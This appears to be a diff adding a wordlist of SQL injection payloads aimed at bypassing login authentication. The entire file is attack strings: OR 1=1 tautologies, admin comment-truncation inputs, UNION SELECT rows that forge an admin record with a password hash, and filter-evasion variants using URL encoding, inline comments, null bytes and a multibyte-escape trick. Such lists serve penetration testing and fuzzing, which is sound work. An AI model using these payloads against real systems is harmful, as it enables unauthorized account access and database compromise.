@@ -1,0 +1,84 @@
+'
+"
+' OR '1'='1
+' OR '1'='1'-- -
+' OR '1'='1'#
+' OR '1'='1'/*
+' OR 1=1-- -
+' OR 1=1#
+' OR 1=1/*
+' OR 1=1 LIMIT 1-- -
+' OR 1=1 LIMIT 1#
+" OR "1"="1
+" OR "1"="1"-- -
+" OR 1=1-- -
+" OR 1=1#
+') OR ('1'='1
+') OR ('1'='1'-- -
+') OR 1=1-- -
+")) OR (("1"="1
+'))) OR 1=1-- -
+" ) OR ( "1"="1
+' OR 'x'='x
+' OR ''='
+" OR ""="
+' OR 1-- -
+' OR true-- -
+' OR 'a' LIKE 'a
+' OR 2>1-- -
+'||'1'='1
+'||1#
+'=0-- -
+'='
+'-'
+' OR '1
+1' OR '1'='1
+1 OR 1=1
+1 OR 1=1-- -
+admin'-- -
+admin'#
+admin'/*
+admin' -- -
+admin'%00
+admin' OR '1'='1
+admin' OR '1'='1'-- -
+admin' OR 1=1-- -
+admin' OR 1=1#
+admin" OR "1"="1
+admin"-- -
+admin"#
+admin')-- -
+admin')#
+admin') OR ('1'='1
+admin' AND 1=1-- -
+admin'||'
+' UNION SELECT 1,'admin','81dc9bdb52d04dc20036dbd8313ed055'-- -
+' UNION SELECT 'admin','81dc9bdb52d04dc20036dbd8313ed055'-- -
+' UNION SELECT NULL,'admin','1234'-- -
+' AND 1=0 UNION SELECT 1,'admin','1234'-- -
+'/**/OR/**/1=1-- -
+'%09OR%091=1-- -
+'%0aOR%0a1=1-- -
+%27%20OR%201=1--%20-
+%22%20OR%201=1--%20-
+'||1=1-- -
+' oR 1=1-- -
+' OR 1=1;-- -
+' OR 1=1;%00
+' OR 1=1%00
+' or 1=1 or ''='
+' OR '1'='1' OR ''='
+' OR 'a'='a' AND ''='
+1' OR '1'='1'-- -
+' OR 0x31=0x31-- -
+' OR char(49)=char(49)-- -
+'*'
+'&'
+'^'
+'%'
+' OR 1 IN (1)-- -
+' OR EXISTS(SELECT 1)-- -
+\
+\' OR 1=1-- -
+%bf%27 OR 1=1-- -
+' OR 1=1 ORDER BY 1-- -
